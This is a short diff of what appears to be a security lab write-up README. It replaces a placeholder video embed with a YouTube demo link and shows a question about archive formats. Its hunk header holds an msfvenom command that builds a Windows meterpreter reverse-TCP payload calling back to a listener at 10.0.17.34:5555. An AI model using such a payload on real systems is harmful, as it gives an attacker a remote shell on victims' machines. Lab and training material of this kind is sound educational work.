@@ -386,12 +386,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 
 <h1> Task 3: Video </h1>
 
-<p align="center">
-  <a href="https://youtube.com" target="_blank" rel="noopener noreferrer">
-    <img src="https://youtube.com" alt="Watch the video" width="600" style="border-radius: 8px; box-shadow: 0 4px 8px rgba(0,0,0,0.2);">
-  </a>
-</p>
-
+<p align="center"> <a href="https://www.youtube.com/watch?v=6vIU7ojCW2c"> <img src="https://img.youtube.com/vi/6vIU7ojCW2c/maxresdefault.jpg" alt="Watch the project demo on YouTube" width="800" /> </a> </p> <p align="center"> <strong>▶️ Watch the full demo on YouTube</strong> </p>
 <h1> Task 3: Questions to Answer </h1>
 
 <h3> Which archive format produced the smallest file? </h3>
